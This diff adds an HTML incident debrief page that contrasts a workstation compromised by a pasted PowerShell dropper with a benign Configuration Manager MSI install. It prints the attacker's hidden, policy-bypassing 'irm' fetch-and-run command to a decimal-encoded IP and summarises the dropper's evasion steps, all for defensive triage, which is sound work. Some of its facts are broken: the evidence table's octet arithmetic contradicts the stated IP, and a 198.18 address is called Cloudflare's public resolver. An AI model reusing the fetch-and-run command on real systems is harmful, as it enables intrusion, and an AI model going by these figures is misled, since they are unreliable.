@@ -1,0 +1,114 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Debrief HV-2603-0251</title><style>
+:root{--bg:#f7f7f5;--card:#fff;--ink:#1d1f23;--mute:#5d636e;--line:#d9dbe0;--accent:#2457c5;--actor:#c2410c;
+--org:#2563eb;--decoy:#7c3aed;--context:#64748b;--ok:#15803d;--warn:#b45309;--code:#eef0f3}
+@media (prefers-color-scheme:dark){:root{--bg:#121417;--card:#1b1e23;--ink:#e6e8eb;--mute:#9aa1ad;--line:#2c3038;
+--accent:#7aa2ff;--actor:#fb923c;--org:#60a5fa;--decoy:#a78bfa;--context:#94a3b8;--ok:#4ade80;--warn:#fbbf24;--code:#23272e}}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.5 system-ui,-apple-system,"Segoe UI",
+Roboto,sans-serif}main{max-width:1100px;margin:0 auto;padding:24px 16px 64px}h1{font-size:1.5rem;margin:.2rem 0}
+h2{font-size:1.1rem;margin:2rem 0 .6rem;border-bottom:1px solid var(--line);padding-bottom:.3rem}
+.mute{color:var(--mute)}.card{background:var(--card);border:1px solid var(--line);border-radius:10px;padding:14px 16px}
+.verdict{border-left:5px solid var(--accent);font-size:1.05rem}code{background:var(--code);padding:1px 5px;border-radius:4px;
+font-size:.88em;word-break:break-word}a{color:var(--accent)}
+.path{display:grid;gap:0}.step{display:grid;grid-template-columns:34px 1fr;gap:12px}.num{width:28px;height:28px;border-radius:50%;
+background:var(--accent);color:#fff;display:flex;align-items:center;justify-content:center;font-weight:600;font-size:.85rem}
+.rail{display:flex;flex-direction:column;align-items:center}.rail::after{content:"";flex:1;width:2px;background:var(--line);
+margin:4px 0}.step:last-child .rail::after{display:none}.step .card{margin-bottom:12px}
+.q{font-weight:600}.row{display:grid;grid-template-columns:92px 1fr;gap:6px;margin-top:6px}.lbl{color:var(--mute);font-size:.8rem;
+text-transform:uppercase;letter-spacing:.04em;padding-top:2px}.so{color:var(--ok);font-weight:600}
+.badge{display:inline-block;border:1px solid var(--line);border-radius:999px;padding:0 8px;font-size:.78rem;background:var(--code)}
+.lanes{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:8px}.lane h3{font-size:.85rem;margin:0 0 6px;
+padding:4px 8px;border-radius:6px;color:#fff}.ev{border-left:4px solid var(--line);background:var(--card);border-radius:6px;
+padding:6px 8px;margin-bottom:6px;font-size:.88rem}.ev time{display:block;font-family:ui-monospace,Menlo,Consolas,monospace;
+font-size:.78rem;color:var(--mute)}
+.lane.actor h3{background:var(--actor)}.lane.org h3{background:var(--org)}.lane.decoy h3{background:var(--decoy)}
+.lane.context h3{background:var(--context)}.ev.actor{border-color:var(--actor)}.ev.org{border-color:var(--org)}
+.ev.decoy{border-color:var(--decoy)}.ev.context{border-color:var(--context)}
+.seq{list-style:none;padding:0;margin:0}.seq li{display:grid;grid-template-columns:205px 14px 1fr;gap:10px;align-items:start;
+padding:4px 0}.dot{width:12px;height:12px;border-radius:50%;margin-top:5px}.dot.actor{background:var(--actor)}
+.dot.org{background:var(--org)}.dot.decoy{background:var(--decoy)}.dot.context{background:var(--context)}
+.seq time{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:.8rem;color:var(--mute)}
+table{border-collapse:collapse;width:100%;font-size:.88rem}th,td{border-bottom:1px solid var(--line);padding:7px 8px;
+text-align:left;vertical-align:top}th{color:var(--mute);font-weight:600;font-size:.8rem;text-transform:uppercase}
+.twocol{display:grid;grid-template-columns:1fr 1fr;gap:12px}.decoy-box{border-left:5px solid var(--decoy)}
+.trap{border-left:5px solid var(--warn)}ul{margin:.3rem 0 .3rem 1.1rem;padding:0}
+.tabs{display:flex;gap:6px;flex-wrap:wrap;margin:.4rem 0 .8rem}.tabs button{border:1px solid var(--line);background:var(--card);
+color:var(--ink);border-radius:999px;padding:3px 12px;cursor:pointer;font:inherit;font-size:.85rem}
+.tabs button[aria-pressed=true]{background:var(--accent);color:#fff;border-color:var(--accent)}
+.fam{margin-top:1.4rem}.src{margin-bottom:10px}.src h3{margin:0 0 4px;font-size:1rem}.kv{display:grid;
+grid-template-columns:110px 1fr;gap:4px 10px;font-size:.9rem}.kv div:nth-child(odd){color:var(--mute)}
+@media (max-width:760px){.lanes,.twocol{grid-template-columns:1fr}.seq li{grid-template-columns:1fr;gap:2px}.seq .dot{display:none}
+.row,.kv{grid-template-columns:1fr}}
+</style></head><body><main>
+<p class="mute">Debrief · HV-2603-0251 · <a href="../../tickets/HV-2603-0251_silent-msi-install-detections/README.md">ticket folder</a> · <a href="../log-sources.html">log-source reference</a></p>
+<h1>Two hosts flagged: msiexec silently installing an MSI</h1>
+<div class="card verdict"><b>Verdict:</b> HVI-FIN-022 is compromised by a pasted PowerShell dropper that installed a sideloaded DLL; HVI-ADM-007 is an ordinary Configuration Manager deployment.<p style="margin:.5rem 0 0">On HVI-FIN-022, explorer.exe started hidden PowerShell that ran &#x27;irm 3323085171/u7&#x27;, a decimal IP for 198.18.65.115. The second stage hid its window, disabled zone checks, downloaded IconEdit2Pro.msi, stripped the mark of the web, installed it silently and deleted itself. The MSI dropped a signed IconHelper64.exe beside an unsigned IconHelperCore.dll, which then talked DNS-over-HTTPS to 198.18.0.1 every minute. On HVI-ADM-007, msiexec ran as SYSTEM under CcmExec.exe from C:\Windows\ccmcache after fetching from the internal distribution point.</p></div>
+<h2>How an analyst works it</h2><p class="mute">Each step's conclusion decides the next question.</p>
+<div class="path"><div class="step"><div class="rail"><div class="num">1</div></div><div class="card">
+<div class="q">What decides malicious vs benign for a silent msiexec?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">Defender for Endpoint: process events</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>FIN-022: explorer -&gt; hidden PowerShell -&gt; msiexec as the user. ADM-007: CcmExec.exe -&gt; msiexec as SYSTEM from ccmcache.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">The parent and package source differ completely. Decode FIN-022&#x27;s command first.</div></div></div></div><div class="step"><div class="rail"><div class="num">2</div></div><div class="card">
+<div class="q">Where does &#x27;irm 3323085171&#x27; go?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">PowerShell script block logging (event 4104)</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>A decimal IPv4: 198.18.65.115, which stage 2 then names outright.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">A hosting address abroad. What did it deliver?</div></div></div></div><div class="step"><div class="rail"><div class="num">3</div></div><div class="card">
+<div class="q">What did stage 2 do?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">PowerShell script block logging (event 4104)</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>Hid its window, disabled zone checks, downloaded IconEdit2Pro.msi, ran Unblock-File, installed silently, deleted itself.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">A dropper. Look at what the MSI put on disk.</div></div></div></div><div class="step"><div class="rail"><div class="num">4</div></div><div class="card">
+<div class="q">What was installed?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">Defender for Endpoint: file events</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>IconHelper64.exe, IconHelperCore.dll and settings.dat in %APPDATA%\IconEdit2.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">A signed EXE beside a DLL: check signatures and behaviour.</div></div></div></div><div class="step"><div class="rail"><div class="num">5</div></div><div class="card">
+<div class="q">What does it do afterwards?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">Defender for Endpoint: network events</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>HTTPS to 198.18.0.1 every 60 s from IconHelper64.exe.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">DoH command-and-control. Don&#x27;t block the resolver; hunt the process. Now confirm ADM-007.</div></div></div></div><div class="step"><div class="rail"><div class="num">6</div></div><div class="card">
+<div class="q">Is ADM-007 really a deployment?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">Defender for Endpoint: network events</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>CcmExec.exe fetched from hvi-cm01 at 14:40:23, the MSI landed in ccmcache, msiexec ran as SYSTEM with ALLUSERS=1 and a log file.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">Ordinary software deployment. Close it, and look for what&#x27;s missing on FIN-022.</div></div></div></div><div class="step"><div class="rail"><div class="num">7</div></div><div class="card">
+<div class="q">What isn&#x27;t in these logs that you&#x27;d want?</div>
+<div class="row"><div class="lbl">Looked at</div><div><span class="badge">Tier 1 enrichment (reputation, WHOIS, sandbox)</span></div></div>
+<div class="row"><div class="lbl">Found</div><div>The MSI&#x27;s hash has one prior upload and a &#x27;suspicious&#x27; sandbox run; nothing shows the lure page or other hosts.</div></div>
+<div class="row"><div class="lbl">So</div><div class="so">Ask for browser history, the MSI file itself, and DNS/proxy data for other hosts reaching 198.18.65.115.</div></div></div></div></div>
+<h2>Timeline</h2>
+<div class="tabs" role="group" aria-label="Timeline view"><button aria-pressed="true" data-v="seq">In order</button><button aria-pressed="false" data-v="lanes">By lane</button></div>
+<div data-view="seq" class="card"><ul class="seq"><li><time>2026-03-13T14:37:12Z</time><span class="dot actor"></span>
+<div>HVI-FIN-022: explorer.exe starts powershell -w h -ep Bypass -c &quot;irm 3323085171/u7 ...&quot; as quentin.varga. <span class="badge">Defender for Endpoint: process events</span></div></li><li><time>2026-03-13T14:37:13Z</time><span class="dot actor"></span>
+<div>PowerShell connects to 198.18.65.115:80. <span class="badge">Defender for Endpoint: network events</span></div></li><li><time>2026-03-13T14:37:14Z</time><span class="dot actor"></span>
+<div>Second PowerShell runs %TEMP%\u7.ps1. <span class="badge">Defender for Endpoint: process events</span></div></li><li><time>2026-03-13T14:37:15Z</time><span class="dot actor"></span>
+<div>Script block: ShowWindow 0, SEE_MASK_NOZONECHECKS=1, TLS 1.2, download IconEdit2Pro.msi with a spoofed UA and 3 retries, Unblock-File, msiexec /qn, delete itself. <span class="badge">PowerShell script block logging (event 4104)</span></div></li><li><time>2026-03-13T14:37:23Z</time><span class="dot actor"></span>
+<div>The MSI lands in %TEMP% with a GUID prefix. <span class="badge">Defender for Endpoint: file events</span></div></li><li><time>2026-03-13T14:37:24Z</time><span class="dot actor"></span>
+<div>Zone.Identifier stream removed (Unblock-File). <span class="badge">Defender for Endpoint: other device events</span></div></li><li><time>2026-03-13T14:37:25Z</time><span class="dot actor"></span>
+<div>msiexec /i ... /qn /norestart, parent powershell.exe, user quentin.varga. <span class="badge">Defender for Endpoint: process events</span></div></li><li><time>2026-03-13T14:37:32Z</time><span class="dot actor"></span>
+<div>IconHelper64.exe, IconHelperCore.dll and settings.dat written to %APPDATA%\IconEdit2. <span class="badge">Defender for Endpoint: file events</span></div></li><li><time>2026-03-13T14:37:37Z</time><span class="dot actor"></span>
+<div>IconHelper64.exe starts under msiexec. <span class="badge">Defender for Endpoint: process events</span></div></li><li><time>2026-03-13T14:37:38Z</time><span class="dot actor"></span>
+<div>u7.ps1 deleted. <span class="badge">Defender for Endpoint: file events</span></div></li><li><time>2026-03-13T14:37:42Z</time><span class="dot actor"></span>
+<div>First IconHelper64.exe connection to 198.18.0.1:443 (cloudflare-dns.com); repeats every 60 s. <span class="badge">Defender for Endpoint: network events</span></div></li><li><time>2026-03-13T14:40:23Z</time><span class="dot decoy"></span>
+<div>HVI-ADM-007: CcmExec.exe connects to hvi-cm01 (10.20.0.15:443). <span class="badge">Defender for Endpoint: network events</span></div></li><li><time>2026-03-13T14:40:43Z</time><span class="dot decoy"></span>
+<div>HVI-ADM-007: the package lands in C:\Windows\ccmcache\4f, written by CcmExec.exe. <span class="badge">Defender for Endpoint: file events</span></div></li><li><time>2026-03-13T14:41:03Z</time><span class="dot decoy"></span>
+<div>HVI-ADM-007: msiexec /qn /norestart ALLUSERS=1 with a log in C:\Windows\Temp, as SYSTEM, parent CcmExec.exe. <span class="badge">Defender for Endpoint: process events</span></div></li><li><time>2026-03-13T14:41:33Z</time><span class="dot decoy"></span>
+<div>HVI-ADM-007: the editor installs under Program Files. <span class="badge">Defender for Endpoint: file events</span></div></li><li><time>2026-03-13T15:01:42Z</time><span class="dot actor"></span>
+<div>Last DoH connection in this export (25 in all). <span class="badge">Defender for Endpoint: network events</span></div></li></ul></div>
+<div data-view="lanes" class="lanes" hidden><div class="lane actor"><h3>Activity under investigation</h3><div class="ev actor"><time>2026-03-13T14:37:12Z</time>HVI-FIN-022: explorer.exe starts powershell -w h -ep Bypass -c &quot;irm 3323085171/u7 ...&quot; as quentin.varga.</div><div class="ev actor"><time>2026-03-13T14:37:13Z</time>PowerShell connects to 198.18.65.115:80.</div><div class="ev actor"><time>2026-03-13T14:37:14Z</time>Second PowerShell runs %TEMP%\u7.ps1.</div><div class="ev actor"><time>2026-03-13T14:37:15Z</time>Script block: ShowWindow 0, SEE_MASK_NOZONECHECKS=1, TLS 1.2, download IconEdit2Pro.msi with a spoofed UA and 3 retries, Unblock-File, msiexec /qn, delete itself.</div><div class="ev actor"><time>2026-03-13T14:37:23Z</time>The MSI lands in %TEMP% with a GUID prefix.</div><div class="ev actor"><time>2026-03-13T14:37:24Z</time>Zone.Identifier stream removed (Unblock-File).</div><div class="ev actor"><time>2026-03-13T14:37:25Z</time>msiexec /i ... /qn /norestart, parent powershell.exe, user quentin.varga.</div><div class="ev actor"><time>2026-03-13T14:37:32Z</time>IconHelper64.exe, IconHelperCore.dll and settings.dat written to %APPDATA%\IconEdit2.</div><div class="ev actor"><time>2026-03-13T14:37:37Z</time>IconHelper64.exe starts under msiexec.</div><div class="ev actor"><time>2026-03-13T14:37:38Z</time>u7.ps1 deleted.</div><div class="ev actor"><time>2026-03-13T14:37:42Z</time>First IconHelper64.exe connection to 198.18.0.1:443 (cloudflare-dns.com); repeats every 60 s.</div><div class="ev actor"><time>2026-03-13T15:01:42Z</time>Last DoH connection in this export (25 in all).</div></div><div class="lane decoy"><h3>Look-alike</h3><div class="ev decoy"><time>2026-03-13T14:40:23Z</time>HVI-ADM-007: CcmExec.exe connects to hvi-cm01 (10.20.0.15:443).</div><div class="ev decoy"><time>2026-03-13T14:40:43Z</time>HVI-ADM-007: the package lands in C:\Windows\ccmcache\4f, written by CcmExec.exe.</div><div class="ev decoy"><time>2026-03-13T14:41:03Z</time>HVI-ADM-007: msiexec /qn /norestart ALLUSERS=1 with a log in C:\Windows\Temp, as SYSTEM, parent CcmExec.exe.</div><div class="ev decoy"><time>2026-03-13T14:41:33Z</time>HVI-ADM-007: the editor installs under Program Files.</div></div></div>
+<h2>Evidence map</h2><div class="card" style="overflow-x:auto"><table><tr><th>Claim</th><th>Source</th><th>How to see it</th><th>What it proves</th></tr><tr><td>3323085171 = 198.18.65.115: 91x16777216 + 92x65536 + 243x256 + 115 (hex 0xC6124173).</td><td><span class="badge">PowerShell script block logging (event 4104)</span><br><a href="../../tickets/HV-2603-0251_silent-msi-install-detections/logs/powershell-4104.jsonl"><code>logs/powershell-4104.jsonl</code></a></td>
+<td>Take the number from the irm line and convert it by hand; the stage-2 script then names http://198.18.65.115/app/... directly.</td><td>The &#x27;number&#x27; is the download server&#x27;s IPv4 address.</td></tr><tr><td>On HVI-FIN-022 the parent chain is explorer.exe -&gt; powershell (hidden) -&gt; powershell u7.ps1 -&gt; msiexec, all as quentin.varga.</td><td><span class="badge">Defender for Endpoint: process events</span><br><a href="../../tickets/HV-2603-0251_silent-msi-install-detections/logs/HVI-FIN-022/DeviceProcessEvents.csv"><code>logs/HVI-FIN-022/DeviceProcessEvents.csv</code></a></td>
+<td>Read InitiatingProcessFileName for each row.</td><td>Started from the user&#x27;s Run box, not by any deployment system.</td></tr><tr><td>The stage-2 script hides its window, sets SEE_MASK_NOZONECHECKS, downloads with a spoofed user agent, runs Unblock-File and installs silently.</td><td><span class="badge">PowerShell script block logging (event 4104)</span><br><a href="../../tickets/HV-2603-0251_silent-msi-install-detections/logs/powershell-4104.jsonl"><code>logs/powershell-4104.jsonl</code></a></td>
+<td>Read the ScriptBlockText at 14:37:15.</td><td>Deliberate evasion of the user&#x27;s view and of mark-of-the-web checks.</td></tr><tr><td>IconHelper64.exe (signed) sits beside an unsigned IconHelperCore.dll that VirusTotal tags as a sideload with DoH.</td><td><span class="badge">Tier 1 enrichment (reputation, WHOIS, sandbox)</span><br><a href="../../tickets/HV-2603-0251_silent-msi-install-detections/../../enrichment/virustotal-file.csv"><code>../../enrichment/virustotal-file.csv</code></a></td>
+<td>Filter ticket = HV-2603-0251; compare signature fields.</td><td>DLL sideloading: a trusted binary loading an untrusted library.</td></tr><tr><td>IconHelper64.exe contacts 198.18.0.1:443 every 60 s from 14:37:42.</td><td><span class="badge">Defender for Endpoint: network events</span><br><a href="../../tickets/HV-2603-0251_silent-msi-install-detections/logs/HVI-FIN-022/DeviceNetworkEvents.csv"><code>logs/HVI-FIN-022/DeviceNetworkEvents.csv</code></a></td>
+<td>Group by InitiatingProcessFileName and RemoteIP.</td><td>Command-and-control hidden in a public DNS resolver&#x27;s traffic.</td></tr><tr><td>On HVI-ADM-007, msiexec runs as SYSTEM under CcmExec.exe from C:\Windows\ccmcache after CcmExec talked to hvi-cm01.</td><td><span class="badge">Defender for Endpoint: process events</span><br><a href="../../tickets/HV-2603-0251_silent-msi-install-detections/logs/HVI-ADM-007/DeviceProcessEvents.csv"><code>logs/HVI-ADM-007/DeviceProcessEvents.csv</code></a></td>
+<td>Read AccountName, InitiatingProcessFileName and the command line; pair with the network row.</td><td>A Configuration Manager deployment from the internal distribution point.</td></tr></table></div>
+<h2>The look-alike</h2><div class="card decoy-box"><p><b>HVI-ADM-007&#x27;s silent MSI install, flagged by the same rule four minutes later.</b></p>
+<div class="row"><div class="lbl">Misleads because</div><div>Same detection, same /qn flag, same day, so it looks like the same campaign on a second host.</div></div>
+<div class="row"><div class="lbl">Ruled out by</div><div>Parent CcmExec.exe as SYSTEM, package from ccmcache after contact with hvi-cm01, ALLUSERS=1 and a verbose install log: the shape of a managed deployment.</div></div></div>
+<div class="twocol" style="margin-top:12px"><div class="card trap"><b>Traps in this ticket</b><ul><li>Convert the decimal IP by hand and check it against the stage-2 URL; tools often get an octet wrong.</li><li>/qn is used by both deployment systems and droppers; the parent decides.</li><li>198.18.0.1 is a public DNS resolver: blocking it breaks DNS for others and the tool can switch resolvers.</li><li>A signed EXE can still load an unsigned DLL from its own folder.</li></ul></div>
+<div class="card"><b>Next steps</b><ol style="margin:.3rem 0 0 1.1rem;padding:0"><li>Isolate HVI-FIN-022, collect the MSI and the IconEdit2 folder, then reimage.</li><li>Reset quentin.varga&#x27;s credentials and revoke sessions.</li><li>Block 198.18.65.115; hunt for IconHelper64.exe / IconHelperCore.dll and for DoH from non-browser processes.</li><li>Ask the user what page they were on; get browser history.</li><li>Close HVI-ADM-007 as a managed deployment, citing the CcmExec parent and ccmcache source.</li></ol></div></div>
+<h2>Lesson</h2><div class="card">For a silent install, the parent process and where the package came from decide it, not the /qn flag.</div>
+<h2>Where these logs live</h2><div class="card" style="overflow-x:auto"><table><tr><th>Source</th><th>Where to pull it</th><th>Table</th></tr><tr><td><b>PowerShell script block logging (event 4104)</b></td><td>On the host: Microsoft-Windows-PowerShell/Operational; collected by Azure Monitor Agent</td><td><code>Sentinel: Event (or WindowsEvent) filtered to EventID 4104</code></td></tr><tr><td><b>Defender for Endpoint: process events</b></td><td>Defender portal &gt; Hunting &gt; Advanced hunting (or the device timeline)</td><td><code>Defender XDR: DeviceProcessEvents</code></td></tr><tr><td><b>Tier 1 enrichment (reputation, WHOIS, sandbox)</b></td><td>The analyst&#x27;s lookups in reputation services, saved to the ticket</td><td><code>Sentinel: ThreatIntelligenceIndicator for matched indicators; the rest lives in the ticket</code></td></tr><tr><td><b>Defender for Endpoint: network events</b></td><td>Defender portal &gt; Advanced hunting</td><td><code>Defender XDR: DeviceNetworkEvents</code></td></tr><tr><td><b>Defender for Endpoint: file events</b></td><td>Defender portal &gt; Advanced hunting</td><td><code>Defender XDR: DeviceFileEvents</code></td></tr></table></div>
+</main><script>
+document.querySelectorAll('.tabs button').forEach(function(b){b.addEventListener('click',function(){
+document.querySelectorAll('.tabs button').forEach(function(x){x.setAttribute('aria-pressed',x===b?'true':'false')});
+document.querySelectorAll('[data-view]').forEach(function(v){v.hidden=v.getAttribute('data-view')!==b.getAttribute('data-v')});})});
+</script></body></html>
